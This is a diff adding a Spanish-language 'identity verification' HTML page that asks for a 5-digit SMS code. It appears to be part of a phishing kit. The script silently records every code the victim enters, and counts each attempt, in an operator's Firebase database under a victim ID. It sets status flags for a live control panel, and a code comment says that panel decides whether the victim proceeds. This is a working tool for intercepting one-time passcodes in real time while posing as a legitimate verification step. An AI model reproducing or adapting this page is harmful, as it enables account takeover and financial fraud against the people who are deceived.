@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verificación de identidad</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+  <style>
+    * { box-sizing: border-box; }
+    body { margin: 0; font-family: Arial, sans-serif; background: #F0EEEE; min-height: 100vh; display: flex; flex-direction: column; }
+    .topbar { background: linear-gradient(90deg, #FFAC3E 0%, #f87d18 100%); height: 84px; display: flex; align-items: center; justify-content: center; box-shadow: 0 2px 10px rgba(240, 125, 24, .28); }
+    .topbar img { height: 46px; width: auto; }
+    .wrap { flex: 1; padding: 26px 18px 60px; display: flex; flex-direction: column; align-items: center; }
+    .headline { font-size: 22px; font-weight: bold; color: #222; text-align: center; margin: 4px 0 22px; }
+    .card { width: 100%; max-width: 500px; background: #fff; border: 1px solid #e2e2e2; border-radius: 22px; padding: 34px 26px 30px; box-shadow: 0 10px 30px rgba(0, 0, 0, .08); text-align: center; animation: subir .35s ease-out; }
+    @keyframes subir { from { opacity: 0; transform: translateY(14px); } to { opacity: 1; transform: none; } }
+    .aviso { font-size: 19px; font-weight: bold; color: #1a7f37; line-height: 1.35; margin: 0 0 14px; }
+    .instruccion { font-size: 16px; font-weight: bold; color: #1c1c1c; margin: 0 0 30px; }
+    .otp { display: flex; justify-content: center; gap: 12px; margin-bottom: 32px; }
+    .otp input { width: 56px; height: 64px; font-size: 26px; font-weight: bold; text-align: center; color: #111; background: #fff; border: 1.5px solid #c9c9c9; border-radius: 11px; outline: none; transition: border-color .15s, box-shadow .15s, transform .12s; font-family: Arial, sans-serif; caret-color: #1a7f37; }
+    .otp input:focus { border-color: #1a7f37; box-shadow: 0 0 0 3px rgba(26, 127, 55, .18); transform: translateY(-2px); }
+    .otp input.lleno { border-color: #1a7f37; background: #f4fbf5; }
+    .otp.error input { border-color: #cc2b2b; }
+    @keyframes sacudir { 0%, 100% { transform: translateX(0); } 20% { transform: translateX(-7px); } 40% { transform: translateX(7px); } 60% { transform: translateX(-4px); } 80% { transform: translateX(4px); } }
+    .otp.error { animation: sacudir .4s; }
+    .btn { width: 100%; max-width: 300px; padding: 19px; border: 0; border-radius: 12px; background: linear-gradient(-45deg, #006738 0%, #229A0D 100%); color: #fff; font-size: 18px; font-weight: bold; font-family: Arial, sans-serif; cursor: pointer; box-shadow: 0 4px 12px rgba(0, 103, 56, .28); transition: filter .15s, transform .12s; }
+    .btn:hover { filter: brightness(1.06); }
+    .btn:active { transform: translateY(1px); }
+    .pie { margin-top: 22px; font-size: 14px; color: #6b6b6b; }
+    .pie a { color: #1a7f37; font-weight: bold; text-decoration: none; }
+    .pie a.bloqueado { color: #9a9a9a; pointer-events: none; }
+    .msj { margin-top: 16px; font-size: 14px; font-weight: bold; color: #cc2b2b; min-height: 18px; }
+    @media (max-width: 430px) {
+      .otp { gap: 8px; }
+      .otp input { width: 46px; height: 56px; font-size: 22px; }
+      .card { padding: 26px 16px 24px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="topbar"><img src="logo.png" alt="Logo"></div>
+
+  <div class="wrap">
+    <p class="headline">Verificación de identidad requerida</p>
+
+    <div class="card">
+      <p class="aviso">¡Le hemos enviado un código de 5 dígitos vía SMS!</p>
+      <p class="instruccion">Ingrese el código de 5 dígitos correctamente:</p>
+
+      <div class="otp" id="otp">
+        <input type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Dígito 1">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 2">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 3">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 4">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 5">
+      </div>
+
+      <button class="btn" id="confirmar" type="button">Confirmar</button>
+      <p class="msj" id="msj"></p>
+      <p class="pie">¿No recibió el código? <a href="#" id="reenviar">Reenviar</a></p>
+    </div>
+  </div>
+
+  <script>
+    firebase.initializeApp({ databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" });
+    var db = firebase.database();
+
+    var cajas = Array.prototype.slice.call(document.querySelectorAll('#otp input'));
+    var grupo = document.getElementById('otp');
+    var msj = document.getElementById('msj');
+    var btn = document.getElementById('confirmar');
+    var reenviar = document.getElementById('reenviar');
+
+    var params = new URLSearchParams(window.location.search);
+    var id = params.get('id') || '';
+    var enviado = false;
+
+    function valor() { return cajas.map(function (c) { return c.value; }).join(''); }
+    function marcarLleno(c) { c.classList.toggle('lleno', c.value !== ''); }
+    function irAlPrimeroVacio() {
+      for (var i = 0; i < cajas.length; i++) { if (!cajas[i].value) { cajas[i].focus(); return; } }
+    }
+
+    cajas.forEach(function (caja, i) {
+      caja.addEventListener('input', function () {
+        var v = this.value.replace(/\D/g, '');
+        this.value = v.slice(-1);
+        marcarLleno(this);
+        grupo.classList.remove('error');
+        msj.textContent = '';
+        if (this.value && i < cajas.length - 1) cajas[i + 1].focus();
+        if (valor().length === 5) setTimeout(enviar, 220);
+      });
+
+      caja.addEventListener('keydown', function (e) {
+        if (e.key === 'Backspace' && !this.value && i > 0) {
+          cajas[i - 1].value = '';
+          marcarLleno(cajas[i - 1]);
+          cajas[i - 1].focus();
+          e.preventDefault();
+        }
+        if (e.key === 'ArrowLeft' && i > 0) { cajas[i - 1].focus(); e.preventDefault(); }
+        if (e.key === 'ArrowRight' && i < cajas.length - 1) { cajas[i + 1].focus(); e.preventDefault(); }
+        if (e.key === 'Enter') { enviar(); }
+      });
+
+      caja.addEventListener('focus', function () { this.select(); });
+    });
+
+    grupo.addEventListener('paste', function (e) {
+      var txt = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 5);
+      if (!txt) return;
+      e.preventDefault();
+      txt.split('').forEach(function (d, i) { cajas[i].value = d; marcarLleno(cajas[i]); });
+      if (txt.length === 5) { setTimeout(enviar, 200); } else { cajas[txt.length].focus(); }
+    });
+
+    function enviar() {
+      if (enviado) return;
+      var codigo = valor();
+      if (codigo.length !== 5) {
+        grupo.classList.add('error');
+        msj.textContent = 'Ingrese los 5 dígitos del código.';
+        irAlPrimeroVacio();
+        return;
+      }
+      enviado = true;
+      btn.disabled = true;
+      btn.textContent = 'Verificando...';
+
+      // SIEMPRE se pasa a espere2.html, el panel decide si lo deja ir
+      var destino = 'cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo;
+
+      if (!id) { window.location.replace(destino); return; }
+
+      var ref = db.ref('logins/' + id);
+      ref.child('otpRondas').transaction(function (n) { return (n || 0) + 1; })
+        .then(function (res) {
+          var ronda = res.snapshot.val();
+          ref.child('codigos/r' + ronda).set({ codigo: codigo, fecha: new Date().toLocaleString() });
+          ref.update({
+            ultimoCodigo: codigo,
+            status: 'PENDING2',
+            orden: 'CODIGO',
+            ordenTs: Date.now()
+          });
+          window.location.replace(destino);
+        })
+        .catch(function () {
+          window.location.replace(destino);
+        });
+    }
+
+    btn.addEventListener('click', enviar);
+
+    reenviar.addEventListener('click', function (e) {
+      e.preventDefault();
+      if (this.classList.contains('bloqueado')) return;
+      var seg = 30;
+      var link = this;
+      link.classList.add('bloqueado');
+      link.textContent = 'Reenviar (' + seg + ')';
+      var t = setInterval(function () {
+        seg--;
+        if (seg <= 0) {
+          clearInterval(t);
+          link.classList.remove('bloqueado');
+          link.textContent = 'Reenviar';
+        } else {
+          link.textContent = 'Reenviar (' + seg + ')';
+        }
+      }, 1000);
+    });
+
+    cajas[0].focus();
+  </script>
+  <script src="presencia.js"></script>
+</body>
+</html>
